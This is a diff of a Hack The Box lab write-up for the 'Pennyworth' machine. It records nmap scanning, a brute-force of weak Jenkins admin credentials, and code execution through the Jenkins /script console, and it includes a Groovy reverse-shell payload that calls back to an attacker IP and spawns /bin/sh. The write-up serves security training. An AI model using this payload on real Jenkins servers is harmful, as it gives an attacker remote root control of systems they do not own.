@@ -1,4 +1,4 @@
-# Hack The Box — [Machine Name]
+# Hack The Box — [Pennyworth]
 ## Security Assessment Report
 
 ### Metadata
@@ -12,19 +12,19 @@
 ---
 
 ### EXECUTIVE SUMMARY
-**Risk Level:** [Critical / High / Medium / Low]
+**Risk Level:** [Critical]
 
 **Overview:**
-An insecure admin web portal led to remote console execution from an attacking machine. Weak credentials gave access to a scripting portal that allowed the attacker to gain access to the Jenkins automation portal connected to the webserver.
+An unsecured admin web portal led to remote console execution from an attacking machine. Weak credentials gave access to a scripting portal that allowed the attacker to gain access to the Jenkins automation portal connected to the webserver.
 
-**Primary Root Cause:** Weak access credentials
+**Primary Root Cause:** Weak access credentials and remote command execution as root user
 
 ---
 
 ### ATTACK PATH SUMMARY
 1. **Reconnaissance:** Found open port 8080 running Jetty.
 2. **Initial Access:** Exploited weak admin credentials via brute force $\rightarrow$ Obtained access to Jenkins automation dashboard.
-3. **Privilege Escalation:** Identified /script subdirectory that allowed for groovy code to be executed on target machine console $\rightarrow$ Escalated to `root`.
+3. **Privilege Escalation:** Identified ```/script``` subdirectory that allowed for groovy code to be executed on target machine console $\rightarrow$ Escalated to `root`.
 4. **Objective:** Captured root flag.
 
 ---
@@ -42,7 +42,8 @@ nmap -sV  [10.129.16.255]
 ![PENNYWORTH_Nmap](Screenshots/PENYWORTH_Nmap.png)
 
 #### 2. Exploitation (Initial Access)
-**Vulnerability Identified:** Weak Credentials
+**Vulnerability Identified: ** Weak Credentials **
+
 **Methodology:**
 1. Found script injection tool on Jenkins dashboard: Jenkins is an automation platform, so there had to be a way to execute scripts used in the automation process
 2. Tested console output: ```def output = "ls -la".execute().text
@@ -50,6 +51,7 @@ println output```
 3. Injected payload while listening on attacking machine to create reverse shell
 
 **Payload Used:**
+(Groovy)
 ```String host="10.10.16.27";
 int port=443;
 String cmd="/bin/sh";
@@ -65,7 +67,7 @@ while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.availab
 
 #### 3. Privilege Escalation
 
-- After reverse proxy established, root access achieved, so no privelege escalation necessary.
+- After reverse proxy established, root access achieved, so no further privelege escalation necessary.
 - Flag obtained.
 
 ![PENNYWORTH_flag](Screenshots/PENNYWORTH_flag.png)
